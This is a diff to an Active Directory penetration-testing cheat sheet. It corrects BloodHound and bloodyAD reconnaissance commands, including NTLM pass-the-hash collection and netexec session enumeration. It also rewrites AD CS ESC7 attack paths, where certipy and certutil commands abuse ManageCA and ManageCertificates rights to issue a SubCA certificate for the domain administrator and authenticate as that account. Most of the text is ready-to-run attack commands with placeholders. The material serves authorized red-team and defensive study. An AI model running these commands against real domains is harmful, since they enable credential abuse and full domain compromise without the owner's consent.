@@ -515,11 +515,11 @@ bloodhound-ce-python -u '<USER>' --hashes 'aad3b435b51404eeaad3b435b51404ee:<NT>
 # https://github.com/SpecterOps/BloodHound — SharpHound is in the Collectors folder
 .\SharpHound.exe -c All --ZipFilename bh.zip
 
-# Alternative: RustHound-CE — fastest single-static-binary collector, supports NTLM hash auth
+# Alternative: RustHound-CE — fastest single-static-binary collector (password or Kerberos; no pass-the-hash)
 # https://github.com/g0h4n/RustHound-CE   (CE-schema fork — emits BloodHound CE JSON)
 # Legacy: github.com/NH-RED-TEAM/RustHound emits BH 4.x JSON; do NOT use against BloodHound CE
 rusthound-ce -d <DOMAIN> -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -i <DC_IP> -z         # cleartext
-rusthound-ce -d <DOMAIN> -u '<USER>@<DOMAIN>' --hashes 'aad3b435b51404eeaad3b435b51404ee:<NT_HASH>' -i <DC_IP> -z   # NTLM hash auth
+bloodhound-ce-python -d <DOMAIN> -u '<USER>' --hashes ':<NT_HASH>' -dc <DC_FQDN> -ns <DC_IP> -c All --zip   # rusthound-ce has no --hashes
 # Add `-f all` for full collection set (default already collects most edges)
 
 # Start BloodHound CE
@@ -537,21 +537,22 @@ rusthound-ce -d <DOMAIN> -u '<USER>@<DOMAIN>' --hashes 'aad3b435b51404eeaad3b435
 > When BloodHound collection is blocked (LDAP signing/LDAPS reset), incomplete, or you suspect **hidden objects** (BloodHound does NOT collect `CN=Deleted Objects`), `bloodyAD` reads live signed LDAP and answers "what can *I* touch?" directly. This is what surfaces edges SharpHound/BHCE miss.
 
 ```bash
-B="--host <DC_FQDN> -d <DOMAIN> -u '<USER>' -p '<PASSWORD>'"
+# array, not a string: zsh does not word-split $B, and quotes inside a string reach the server literally
+B=(--host <DC_FQDN> -d <DOMAIN> -u '<USER>' -p '<PASSWORD>')
 
 # THE key recon command — every object the current principal can write/own, attr-by-attr
-bloodyAD $B get writable
-bloodyAD $B get writable --detail          # include the specific writable attributes
+bloodyAD "${B[@]}" get writable
+bloodyAD "${B[@]}" get writable --detail          # include the specific writable attributes
 
 # Inbound DACL of a single object — who controls it (resolve SIDs + decode the SDDL)
-bloodyAD $B get object '<TARGET_SAM_or_DN>' --resolve-sd
+bloodyAD "${B[@]}" get object '<TARGET_SAM_or_DN>' --resolve-sd
 
 # Generic search / specific attributes (SPNs, UAC, members, delegation, links)
-bloodyAD $B get search --filter '(objectClass=user)' --attr sAMAccountName,servicePrincipalName,userAccountControl
-bloodyAD $B get object '<USER>' --attr msDS-AllowedToActOnBehalfOfOtherIdentity,msDS-KeyCredentialLink
+bloodyAD "${B[@]}" get search --filter '(objectClass=user)' --attr sAMAccountName,servicePrincipalName,userAccountControl
+bloodyAD "${B[@]}" get object '<USER>' --attr msDS-AllowedToActOnBehalfOfOtherIdentity,msDS-KeyCredentialLink
 
 # Children of an OU / find empty staging OUs (dMSA / BadSuccessor recon — see §5.4)
-bloodyAD $B get children --target 'OU=<OU>,DC=<DOMAIN>,DC=<TLD>'
+bloodyAD "${B[@]}" get children --target 'OU=<OU>,DC=<DOMAIN>,DC=<TLD>'
 
 # Over SOCKS (pivot): bloodyAD -s socks5://127.0.0.1:1080 ...   (faster/saner than proxychased BloodHound)
 ```
@@ -576,7 +577,7 @@ netexec smb <DC_IP> -u '<USER>' -p '<PASSWORD>' --pass-pol
 netexec smb <SUBNET>/24 -u '<USER>' -p '<PASSWORD>' --shares
 
 # Sessions (find where users are logged in)
-netexec smb <SUBNET>/24 -u '<USER>' -p '<PASSWORD>' --sessions
+netexec smb <SUBNET>/24 -u '<USER>' -p '<PASSWORD>' --smb-sessions
 
 # Logged-on users
 netexec smb <SUBNET>/24 -u '<USER>' -p '<PASSWORD>' --loggedon-users
@@ -2464,8 +2465,9 @@ certipy-ad req -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -ca '<CA_NAME>' -template '<
 # 1. Add yourself as CA officer (requires ManageCA)
 certipy-ad ca -ca '<CA_NAME>' -add-officer '<USER>' -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -dc-ip <DC_IP>
 
-# 2. Enable EDITF_ATTRIBUTESUBJECTALTNAME2 flag
-certipy-ad ca -ca '<CA_NAME>' -enable-flag EDITF_ATTRIBUTESUBJECTALTNAME2 -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -dc-ip <DC_IP>
+# 2. Enable EDITF_ATTRIBUTESUBJECTALTNAME2 — Certipy 5 cannot set CA flags, so run this from Windows as the ManageCA user
+certutil -config "<CA_HOST>\<CA_NAME>" -setreg policy\EditFlags +EDITF_ATTRIBUTESUBJECTALTNAME2
+# Only takes effect after CertSvc restarts, which needs admin on the CA. No restart → use the SubCA chain in attack path 2 below.
 
 # 3. Now exploit as ESC1/ESC6 — request cert with arbitrary UPN
 certipy-ad req -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -ca '<CA_NAME>' -template 'User' -upn 'administrator@<DOMAIN>' -target <DC_IP>
@@ -2473,16 +2475,29 @@ certipy-ad req -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -ca '<CA_NAME>' -template 'U
 # 4. Authenticate with the certificate
 certipy-ad auth -pfx administrator.pfx -dc-ip <DC_IP> -domain <DOMAIN>
 
-# Attack path 2: ManageCertificates → approve pending requests
-# If a template requires CA manager approval (pending state):
-# 1. Request a certificate (it goes to pending)
-certipy-ad req -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -ca '<CA_NAME>' -template '<TEMPLATE>' -upn 'administrator@<DOMAIN>' -target <DC_IP>
-# Note the request ID from output
+# Attack path 2: ManageCA + ManageCertificates → SubCA (needs no CA restart)
+# 1. Add yourself as CA officer so you also hold ManageCertificates
+certipy-ad ca -ca '<CA_NAME>' -add-officer '<USER>' -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -dc-ip <DC_IP>
 
-# 2. Approve the pending request (requires ManageCertificates)
+# 2. Enable the built-in SubCA template on the CA (ManageCA)
+certipy-ad ca -ca '<CA_NAME>' -enable-template SubCA -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -dc-ip <DC_IP>
+
+# 3. Request a certificate as domain admin — denied because a normal user cannot enrol in SubCA. Note the request ID and answer y to save the private key
+certipy-ad req -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -ca '<CA_NAME>' -template 'SubCA' -upn 'administrator@<DOMAIN>' -target <DC_IP>
+
+# 4. Issue the denied request (ManageCertificates)
 certipy-ad ca -ca '<CA_NAME>' -issue-request <REQUEST_ID> -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -dc-ip <DC_IP>
 
-# 3. Retrieve the issued certificate
+# 5. Retrieve the now-issued certificate
+certipy-ad req -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -ca '<CA_NAME>' -retrieve <REQUEST_ID> -target <DC_IP>
+
+# 6. Authenticate with the certificate
+certipy-ad auth -pfx administrator.pfx -dc-ip <DC_IP> -domain <DOMAIN>
+
+# Attack path 3: ManageCertificates alone → approve a pending request on a template that already needs manager approval
+# Only works when such a template exists and someone (you or a victim) already has or can file a request against it.
+certipy-ad req -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -ca '<CA_NAME>' -template '<APPROVAL_TEMPLATE>' -upn 'administrator@<DOMAIN>' -target <DC_IP>
+certipy-ad ca  -ca '<CA_NAME>' -issue-request <REQUEST_ID> -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -dc-ip <DC_IP>
 certipy-ad req -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -ca '<CA_NAME>' -retrieve <REQUEST_ID> -target <DC_IP>
 ```
 
